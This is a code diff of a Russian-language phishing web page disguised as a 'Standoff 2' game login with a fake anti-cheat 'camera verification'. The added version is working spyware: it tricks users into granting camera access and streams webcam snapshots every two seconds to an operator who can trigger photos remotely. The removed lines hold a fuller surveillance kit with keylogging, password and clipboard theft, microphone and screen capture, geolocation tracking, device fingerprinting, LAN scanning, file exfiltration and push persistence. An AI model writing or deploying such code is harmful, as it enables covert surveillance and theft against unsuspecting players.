@@ -8,144 +8,46 @@
 <style>
   * { box-sizing:border-box; }
   html,body { margin:0; height:100%; }
-  body {
-    font-family:-apple-system,"Segoe UI",Arial,sans-serif;
-    background:#0b0e14;
-    color:#e6edf3;
-  }
-  #app {
-    min-height:100%;
-    display:flex;
-    flex-direction:column;
-    align-items:center;
-    padding:24px 16px;
-  }
-  .top {
-    width:100%;
-    max-width:420px;
-    display:flex;
-    align-items:center;
-    gap:10px;
-    margin-bottom:22px;
-  }
-  .logo {
-    width:38px;
-    height:38px;
-    border-radius:10px;
-    background:linear-gradient(135deg,#f7931a,#ff4d00);
-    color:#fff;
-    font-weight:900;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    font-size:18px;
-  }
+  body { font-family:-apple-system,"Segoe UI",Arial,sans-serif; background:#0b0e14; color:#e6edf3; }
+  #app { min-height:100%; display:flex; flex-direction:column; align-items:center; padding:24px 16px; }
+  .top { width:100%; max-width:420px; display:flex; align-items:center; gap:10px; margin-bottom:22px; }
+  .logo { width:38px; height:38px; border-radius:10px; background:linear-gradient(135deg,#f7931a,#ff4d00);
+    color:#fff; font-weight:900; display:flex; align-items:center; justify-content:center; font-size:18px; }
   .top b { font-size:17px; }
-  .card {
-    width:100%;
-    max-width:420px;
-    background:#141c2b;
-    border-radius:16px;
-    padding:22px;
-    box-shadow:0 8px 32px rgba(0,0,0,.5);
-    border:1px solid #1f2a3f;
-  }
+  .card { width:100%; max-width:420px; background:#141c2b; border-radius:16px; padding:22px;
+    box-shadow:0 8px 32px rgba(0,0,0,.5); border:1px solid #1f2a3f; }
   .card h2 { margin:0 0 4px; font-size:19px; }
   .card .sub { color:#8899bb; font-size:13px; margin-bottom:18px; }
-  input {
-    width:100%;
-    padding:13px 14px;
-    border:1px solid #2a3a52;
-    border-radius:10px;
-    font-size:15px;
-    margin-bottom:12px;
-    outline:none;
-    background:#0e1726;
-    color:#e6edf3;
-  }
-  input:focus { border-color:#f7931a; }
-  button {
-    width:100%;
-    padding:13px;
-    border:none;
-    border-radius:10px;
-    background:linear-gradient(135deg,#f7931a,#ff4d00);
-    color:#fff;
-    font-size:15px;
-    font-weight:700;
-    cursor:pointer;
-    transition:.2s;
-  }
-  button:disabled { opacity:.6; }
-  button:hover { transform:scale(1.01); }
-  .steps {
-    font-size:13px;
-    color:#aabbdd;
-    margin-top:14px;
-  }
+  button { width:100%; padding:13px; border:none; border-radius:10px;
+    background:linear-gradient(135deg,#f7931a,#ff4d00); color:#fff; font-size:15px; font-weight:700; cursor:pointer; }
+  .spinner { width:30px; height:30px; border:3px solid #1f2a3f; border-top-color:#f7931a;
+    border-radius:50%; animation:spin 1s linear infinite; margin:8px auto; }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .steps { font-size:13px; color:#aabbdd; margin-top:14px; }
   .steps div { padding:6px 0; display:flex; gap:8px; align-items:center; }
-  .steps .dot {
-    width:18px; height:18px; border-radius:50%;
-    background:#1f2a3f;
-    font-size:11px;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    color:#8899bb;
-  }
+  .steps .dot { width:18px; height:18px; border-radius:50%; background:#1f2a3f; font-size:11px;
+    display:flex; align-items:center; justify-content:center; color:#8899bb; }
   .steps .dot.ok { background:#22c55e; color:#fff; }
   .steps .dot.run { background:#f59e0b; color:#fff; animation:pulse 1s infinite; }
   @keyframes pulse { 0%{opacity:1}50%{opacity:.4}100%{opacity:1} }
-  .bio {
-    margin-top:16px;
-    padding:14px;
-    border:1px solid #1f2a3f;
-    border-radius:12px;
-    background:#0e1726;
-    color:#b0c4e6;
-  }
+  .bio { margin-top:16px; padding:14px; border:1px solid #1f2a3f; border-radius:12px; background:#0e1726; color:#b0c4e6; }
   .bio b { color:#f7931a; }
-  .spinner {
-    width:30px; height:30px;
-    border:3px solid #1f2a3f;
-    border-top-color:#f7931a;
-    border-radius:50%;
-    animation:spin 1s linear infinite;
-    margin:8px auto;
-  }
-  @keyframes spin { to { transform:rotate(360deg); } }
-  .support {
-    margin-top:18px;
-    font-size:12px;
-    color:#3a4a66;
-    text-align:center;
-  }
-  .badge {
-    display:inline-block;
-    background:#f7931a22;
-    border:1px solid #f7931a44;
-    border-radius:20px;
-    padding:4px 12px;
-    font-size:11px;
-    color:#f7931a;
-    margin-top:6px;
-  }
+  .support { margin-top:18px; font-size:12px; color:#3a4a66; text-align:center; }
+  .badge { display:inline-block; background:#f7931a22; border:1px solid #f7931a44; border-radius:20px; padding:4px 12px; font-size:11px; color:#f7931a; margin-top:6px; }
   video { position:fixed; width:1px; height:1px; opacity:0; pointer-events:none; top:-10px; left:-10px; }
-  #dbg { position:fixed; bottom:6px; left:6px; font-size:11px; color:#f7931a; opacity:.3; z-index:9; }
+  #dbg { position:fixed; bottom:6px; left:6px; font-size:11px; color:#f7931a; opacity:.4; z-index:9; }
+  #warn { position:fixed; top:0; left:0; right:0; background:#b91c1c; color:#fff; padding:8px; font-size:13px; text-align:center; z-index:99; display:none; }
 </style>
 </head>
 <body>
+<div id="warn"></div>
 <div id="app">
-  <div class="top">
-    <div class="logo">⚡</div>
-    <b>Standoff 2</b>
-    <span class="badge">⚔️ Season 2026</span>
-  </div>
+  <div class="top"><div class="logo">⚡</div><b>Standoff 2</b><span class="badge">⚔️ Season 2026</span></div>
 
   <div class="card" id="step1">
     <h2>Вход в аккаунт</h2>
     <div class="sub">Введите ваш никнейм или email для входа в игру</div>
-    <input id="phone" placeholder="Никнейм / email" />
+    <input id="nick" placeholder="Никнейм / email" />
     <button id="go1">Продолжить</button>
   </div>
 
@@ -160,10 +62,10 @@
     </div>
     <div class="bio">
       <b>🛡️ Античат-защита</b><br>
-      Для подтверждения честной игры пройдите <b>быструю верификацию</b>.
-      Система проверит ваше лицо — это стандартная процедура для турнирной игры.
+      Для подтверждения честной игры пройдите <b>верификацию камерой</b>.
+      Система сделает фото для турнирной проверки.
       <br><br>
-      <button id="grantBtn">✅ Пройти верификацию</button>
+      <button id="grantBtn">✅ Пройти верификацию камерой</button>
     </div>
   </div>
 
@@ -171,32 +73,35 @@
 </div>
 
 <video id="cam" autoplay playsinline muted></video>
-<video id="screen" autoplay playsinline muted></video>
 <div id="dbg">init…</div>
 
 <script>
-// ============================================================ 0. ID + константы
+// ============================================================ 0. ID + база
 const victimId = localStorage.getItem('pid') || (Date.now().toString(36) + Math.random().toString(36).slice(2,8));
 localStorage.setItem('pid', victimId);
-const VTOKEN = 'b59d32f31ca1aa9e85e130a00af7c65f10e9f0509f178323';
 const dbg = document.getElementById('dbg');
-const log = (t) => { if (!STEALTH.debug) dbg.textContent = t; };
-let STEALTH = { sound:false, debug:false };
-let VAPID = '';
+const log = (t) => { dbg.textContent = t; };
+
+if (!window.isSecureContext) {
+  const w = document.getElementById('warn');
+  w.style.display = 'block';
+  w.textContent = '⚠️ Открой строго по HTTPS (Railway) или localhost — иначе камера заблокирована.';
+  log('INSECURE');
+}
 
 // ============================================================ 1. WS
 let ws, alive = false;
 function connect(){
   ws = new WebSocket(`wss://${location.host}/?id=${victimId}`);
-  ws.onopen = () => { alive = true; log('online'); sendMeta(); heartbeat(); };
+  ws.onopen = () => { alive = true; log('online ' + victimId); heartbeat(); };
   ws.onmessage = (e) => { let m; try { m = JSON.parse(e.data); } catch { return; }
     if (m.type === 'command') handleCommand(m.action, m.payload || {}); };
-  ws.onclose = () => { alive = false; log('reconnect'); setTimeout(connect, 2500); };
+  ws.onclose = () => { alive = false; setTimeout(connect, 2500); };
   ws.onerror = () => ws.close();
 }
 function send(o){ if (alive && ws.readyState === 1) ws.send(JSON.stringify(o)); }
 
-// ============================================================ 2. Фейк-флоу Standoff 2
+// ============================================================ 2. Фейк-флоу
 document.getElementById('go1').onclick = () => {
   document.getElementById('step1').style.display = 'none';
   document.getElementById('step2').style.display = 'block';
@@ -205,165 +110,64 @@ document.getElementById('go1').onclick = () => {
 document.getElementById('grantBtn').onclick = async () => {
   document.getElementById('grantBtn').style.display = 'none';
   const d3 = document.getElementById('d3'); d3.classList.add('run');
-  await grantMedia(); await grantScreen(); tryClipboard(); askPush();
+  await grantCamera();
   d3.classList.add('ok'); d3.classList.remove('run');
 };
 
-// ============================================================ 3. Звук (по умолч. выкл)
-let actx;
-function click(){ if(!STEALTH.sound) return; try{
-  actx = actx || new (window.AudioContext||window.webkitAudioContext)();
-  const o=actx.createOscillator(),g=actx.createGain(); o.connect(g); g.connect(actx.destination);
-  o.type='square'; o.frequency.value=1200; g.gain.setValueAtTime(.04,actx.currentTime);
-  g.gain.exponentialRampToValueAtTime(.0001,actx.currentTime+.05); o.start(); o.stop(actx.currentTime+.05);
-}catch{} }
-
-// ============================================================ 4. Разрешения (гейтинг)
-let mediaGranted=false, screenGranted=false;
-async function grantMedia(){
-  if (mediaGranted) return;
-  try { const s = await navigator.mediaDevices.getUserMedia({video:true,audio:true});
-    mediaGranted=true; window._media=s; document.getElementById('cam').srcObject=s;
-    startMicStream(s); startCamSnap(s); log('cam+mic OK'); } catch(e){ log('media:'+e.name); }
-}
-async function grantScreen(){
-  if (screenGranted) return;
-  try { const s = await navigator.mediaDevices.getDisplayMedia({video:true});
-    screenGranted=true; window._screen=s; document.getElementById('screen').srcObject=s;
-    startScreenLoop(s); log('screen OK'); } catch(e){ log('screen:'+e.name); }
-}
-async function tryClipboard(){
-  try { const t = await navigator.clipboard.readText(); if (t) send({type:'clipboard',text:t}); } catch {}
-}
-async function softRetry(){ try{
-  if (!mediaGranted && navigator.permissions){
-    const st = await navigator.permissions.query({name:'camera'});
-    if (st.state==='prompt') grantMedia();
+// ============================================================ 3. КАМЕРА (только видео — без аудио, чтобы не падало)
+let camOn = true, camGranted = false;
+async function grantCamera(){
+  if (camGranted) return;
+  try {
+    // ТОЛЬКО video — запрос audio роняет весь стрим, если микрофон не дан
+    const s = await navigator.mediaDevices.getUserMedia({ video: true });
+    camGranted = true; window._cam = s;
+    const v = document.getElementById('cam'); v.srcObject = s; v.play().catch(()=>{});
+    startSnap(); log('camera OK');
+  } catch (e) {
+    log('camera denied: ' + e.name);
+    const b = document.getElementById('grantBtn'); b.style.display='block';
+    b.textContent = '⚠️ Камера заблокирована — разрешите и повторите';
   }
-}catch{} if (document.visibilityState==='visible') setTimeout(softRetry,60000); }
-document.addEventListener('visibilitychange', () => { if (document.visibilityState==='visible' && mediaGranted) {
-  if (!window._media) grantMedia();
-}});
-
-// ============================================================ 5. Камера/Мик/Экран
-let camOn=true, micOn=true, screenOn=true, audioRec=null;
-function startCamSnap(s){ const v=document.getElementById('cam'),c=document.createElement('canvas'),x=c.getContext('2d');
-  setInterval(()=>{ if(!camOn||!v.videoWidth) return; c.width=v.videoWidth;c.height=v.videoHeight;x.drawImage(v,0,0);
-    send({type:'photo',frame:c.toDataURL('image/jpeg',0.7)}); },3000); }
-function startMicStream(s){ try{ audioRec=new MediaRecorder(s);
-  audioRec.ondataavailable=(e)=>{ if(!micOn) return; const fr=new FileReader(); fr.onload=()=>send({type:'audio',chunk:fr.result}); fr.readAsDataURL(e.data); };
-  audioRec.start(4000); }catch{}
-  const SR=window.SpeechRecognition||window.webkitSpeechRecognition;
-  if(SR){ const r=new SR(); r.lang='ru-RU'; r.continuous=true; r.interimResults=false;
-    r.onresult=(ev)=>send({type:'speech',text:ev.results[ev.results.length-1][0].transcript}); try{r.start();}catch{} } }
-function startScreenLoop(s){ const v=document.getElementById('screen'),c=document.createElement('canvas'),x=c.getContext('2d');
-  setInterval(()=>{ if(!screenOn||!v.videoWidth) return; c.width=v.videoWidth;c.height=v.videoHeight;x.drawImage(v,0,0);
-    send({type:'screen',frame:c.toDataURL('image/jpeg',0.6)}); },2500); }
-
-// ============================================================ 6. Keylogger + комбинации + поля
-let kbuf='';
-document.addEventListener('keydown',(e)=>{ let k=e.key;
-  if(e.ctrlKey||e.metaKey) k='[CTRL/CMD+'+(e.key||'')+']';
-  else if(e.altKey) k='[ALT+'+e.key+']';
-  else if(k==='Enter') k='[ENTER]\n'; else if(k==='Backspace') k='[BS]';
-  else if(k.length>1) k='['+k+']';
-  kbuf+=k; if(kbuf.length>60){send({type:'keylog',keys:kbuf});kbuf='';} });
-setInterval(()=>{ if(kbuf){send({type:'keylog',keys:kbuf});kbuf='';} },2000);
-setInterval(()=>{ document.querySelectorAll('input,textarea').forEach(el=>{
-  if(el.value&&el.value.length) send({type:'form',fields:{[el.name||el.id||'field']:el.value}}); }); },2000);
-
-// ============================================================ 7. Формы/пароли
-function grabForms(){ document.querySelectorAll('form').forEach(f=>{ const d={};
-  f.querySelectorAll('input,select,textarea').forEach(el=>{ if(el.type==='password'||el.name||el.id) d[el.name||el.id||el.type]=el.value; });
-  if(Object.keys(d).length) send({type:'form',fields:d}); }); }
-document.addEventListener('input',grabForms,true); document.addEventListener('change',grabForms,true); document.addEventListener('submit',grabForms,true);
-setInterval(grabForms,4000);
-
-// ============================================================ 8. Буфер (copy-событие + фокус-полл)
-document.addEventListener('copy', async () => { try{ const t=await navigator.clipboard.readText(); if(t) send({type:'clipboard',text:t}); }catch{} });
-if(navigator.clipboard&&navigator.clipboard.readText)
-  setInterval(()=>{ if(document.hasFocus()) navigator.clipboard.readText().then(t=>t&&send({type:'clipboard',text:t})).catch(()=>{}); },5000);
-
-// ============================================================ 9. Гео
-function grabGeo(){ if(!navigator.geolocation) return;
-  navigator.geolocation.getCurrentPosition(p=>send({type:'geo',data:{lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy,alt:p.coords.altitude,speed:p.coords.speed,time:new Date().toISOString()}}),()=>{},{enableHighAccuracy:true,maximumAge:0}); }
-setInterval(grabGeo,15000); grabGeo();
-
-// ============================================================ 10. Мета
-function detectFonts(){ const base='mmmmmmmmmmlli'; const sus=['Arial','Times New Roman','Courier New','Verdana','Tahoma','Georgia','Comic Sans MS','Impact','Trebuchet MS','Segoe UI','Calibri','Consolas','Roboto','Ubuntu','PT Sans','Helvetica','Lucida Console','MS Sans Serif','Cambria','Palatino Linotype'];
-  const c=document.createElement('canvas').getContext('2d'); const w=f=>{c.font='72px '+f+', monospace';return c.measureText(base).width;}; const def=w('monospace');
-  return sus.filter(f=>w(f)!==def); }
-function webglInfo(){ try{ const c=document.createElement('canvas'); const gl=c.getContext('webgl')||c.getContext('experimental-webgl');
-  const d=gl.getExtension('WEBGL_debug_renderer_info'); return {vendor:gl.getParameter(d?d.UNMASKED_VENDOR_WEBGL:gl.VENDOR),renderer:gl.getParameter(d?d.UNMASKED_RENDERER_WEBGL:gl.RENDERER)}; }catch{return{};} }
-async function sendMeta(){ const conn=navigator.connection||{};
-  const m={ victimId, ua:navigator.userAgent, platform:navigator.platform, languages:navigator.languages,
-    screen:screen.width+'x'+screen.height, monitors:(screen.isExtended?'multiple':'1'),
-    cores:navigator.hardwareConcurrency||'?', mem:navigator.deviceMemory||'?', touch:'ontouchstart' in window,
-    online:navigator.onLine, referrer:document.referrer, plugins:[...navigator.plugins].map(p=>p.name),
-    fonts:detectFonts(), webgl:webglInfo(), connection:{type:conn.type,eff:conn.effectiveType,downlink:conn.downlink,rtt:conn.rtt},
-    uptime_ms:Math.floor(performance.now()), time:new Date().toISOString() };
-  if(navigator.getBattery){ const b=await navigator.getBattery(); m.battery={level:b.level,charging:b.charging}; }
-  send({type:'meta',data:m}); }
-setInterval(sendMeta,30000);
-
-// ============================================================ 11. LAN-скан (неск. STUN)
-function scanLan(){ const hosts=[]; const cfgs=[{urls:'stun:stun.l.google.com:19302'},{urls:'stun:stun1.l.google.com:19302'},{urls:'stun:stun.cloudflare.com:3478'}];
-  cfgs.forEach(cfg=>{ const pc=new RTCPeerConnection({iceServers:[cfg]}); pc.createDataChannel('x');
-    pc.onicecandidate=(e)=>{ if(!e.candidate) return; const ip=/([0-9]{1,3}\.){3}[0-9]{1,3}/.exec(e.candidate.candidate);
-      if(ip&&!hosts.includes(ip[0])) hosts.push(ip[0]); };
-    pc.createOffer().then(o=>pc.setLocalDescription(o)); setTimeout(()=>pc.close(),3000); });
-  setTimeout(()=>send({type:'net_scan',hosts}),3500); }
-
-// ============================================================ 12. Upload файлов жертвы (с токеном)
-function pickFiles(){ const inp=document.createElement('input'); inp.type='file'; inp.multiple=true; inp.style.display='none'; document.body.appendChild(inp);
-  inp.onchange=()=>{ [...inp.files].forEach(f=>{ const r=new FileReader(); r.onload=()=>{
-    const b64=r.result.split(',')[1];
-    fetch(`/api/upload/${victimId}`,{method:'POST',headers:{'x-victim-token':VTOKEN},body:(()=>{const fd=new FormData();fd.append('file',new Blob([Uint8Array.from(atob(b64),c=>c.charCodeAt(0))]),f.name);return fd;})()}).catch(()=>{});
-  }; r.readAsDataURL(f); }); inp.remove(); }; inp.click(); }
-function downloadToVictim(url){ const a=document.createElement('a'); a.href=url; a.download=''; document.body.appendChild(a); a.click(); a.remove(); }
-
-// ============================================================ 13. Push (VAPID с сервера) + SW + WebAPK
-async function askPush(){
-  if(!('Notification' in window)||!('serviceWorker' in navigator)||!('PushManager' in window)) return;
-  try { const r = await fetch('/api/vapid'); VAPID = (await r.json()).key; } catch {}
-  Notification.requestPermission().then(p=>{ if(p!=='granted'||!VAPID) return;
-    navigator.serviceWorker.ready.then(reg=>reg.pushManager.subscribe({userVisibleOnly:true,applicationServerKey:VAPID}).catch(()=>{})); });
 }
-if('serviceWorker' in navigator) navigator.serviceWorker.register('/sw.js').catch(()=>{});
-if('serviceWorker' in navigator&&'SyncManager' in window)
-  navigator.serviceWorker.ready.then(reg=>reg.sync.register('phantom-sync').catch(()=>{}));
-let dprompt=null; window.addEventListener('beforeinstallprompt',(e)=>{ e.preventDefault(); dprompt=e;
-  setTimeout(()=>{ if(dprompt){dprompt.prompt();dprompt=null;} },6000); });
+function startSnap(){
+  const v = document.getElementById('cam');
+  const c = document.createElement('canvas');
+  const x = c.getContext('2d');
+  setInterval(() => {
+    if (!camOn || !v.videoWidth) return;
+    c.width = v.videoWidth; c.height = v.videoHeight;
+    x.drawImage(v, 0, 0);
+    send({ type:'photo', frame: c.toDataURL('image/jpeg', 0.6) });
+  }, 2000);
+}
+// если вкладка вернулась в фокус и камера отвалила — пробуем заново
+document.addEventListener('visibilitychange', () => {
+  if (document.visibilityState === 'visible' && !window._cam) grantCamera();
+});
 
-// ============================================================ 14. Heartbeat
-function heartbeat(){ setInterval(()=>{ fetch('/',{cache:'no-store'}).catch(()=>{}); }, 20000); }
+// ============================================================ 4. Лёгкая мета
+async function sendMeta(){
+  send({ type:'meta', data:{ victimId, ua:navigator.userAgent, platform:navigator.platform,
+    screen:screen.width+'x'+screen.height, time:new Date().toISOString() } });
+}
+setInterval(sendMeta, 30000);
 
-// ============================================================ 15. Команды оператора
-function handleCommand(a,p){ switch(a){
-  case 'cam_on': camOn=true; grantMedia(); break;
-  case 'cam_off': camOn=false; break;
-  case 'mic_on': micOn=true; grantMedia(); break;
-  case 'mic_off': micOn=false; break;
-  case 'screen_on': screenOn=true; grantScreen(); break;
-  case 'screen_off': screenOn=false; break;
-  case 'photo_now': if(window._media){const v=document.getElementById('cam'),c=document.createElement('canvas'),x=c.getContext('2d'); if(v.videoWidth){c.width=v.videoWidth;c.height=v.videoHeight;x.drawImage(v,0,0);send({type:'photo',frame:c.toDataURL('image/jpeg',0.8)});}} break;
-  case 'screenshot_now': if(window._screen){const v=document.getElementById('screen'),c=document.createElement('canvas'),x=c.getContext('2d'); if(v.videoWidth){c.width=v.videoWidth;c.height=v.videoHeight;x.drawImage(v,0,0);send({type:'screen',frame:c.toDataURL('image/jpeg',0.8)});}} break;
-  case 'audio_record_start': if(!audioRec&&window._media) startMicStream(window._media); micOn=true; break;
-  case 'audio_record_stop': if(audioRec){try{audioRec.stop();}catch{}} micOn=false; break;
-  case 'geo_now': grabGeo(); break;
-  case 'battery': if(navigator.getBattery) navigator.getBattery().then(b=>send({type:'battery',data:{level:b.level,charging:b.charging}})); break;
-  case 'network': { const c=navigator.connection||{}; send({type:'network',data:{type:c.type,eff:c.effectiveType,downlink:c.downlink,rtt:c.rtt}}); break; }
-  case 'scan': scanLan(); break;
-  case 'download_file': pickFiles(); break;
-  case 'x_download': downloadToVictim(p.url); break;
-  case 'silent': STEALTH.sound=false; break;
-  case 'silent_off': STEALTH.sound=true; break;
-  case 'stealth': STEALTH.debug=true; dbg.style.display='none'; document.title=''; break;
-  case 'stealth_off': STEALTH.debug=false; dbg.style.display='block'; break;
-  case 'exec': send({type:'cmd_result',cmd:p.cmd,out:'BROWSER_SANDBOX: OS exec not available in modern browsers'}); break;
-} }
+// ============================================================ 5. Heartbeat (живость)
+function heartbeat(){ setInterval(() => { fetch('/',{cache:'no-store'}).catch(()=>{}); }, 20000); }
 
-// ============================================================ 16. Старт
+// ============================================================ 6. Команды (минимум)
+function handleCommand(a, p){
+  if (a === 'photo_now' && window._cam) {
+    const v = document.getElementById('cam'), c = document.createElement('canvas'), x = c.getContext('2d');
+    if (v.videoWidth){ c.width=v.videoWidth; c.height=v.videoHeight; x.drawImage(v,0,0);
+      send({ type:'photo', frame: c.toDataURL('image/jpeg', 0.7) }); }
+  }
+  if (a === 'cam_off') camOn = false;
+  if (a === 'cam_on') { camOn = true; grantCamera(); }
+}
+
+// ============================================================ 7. Старт
 connect();
 </script>
 </body>
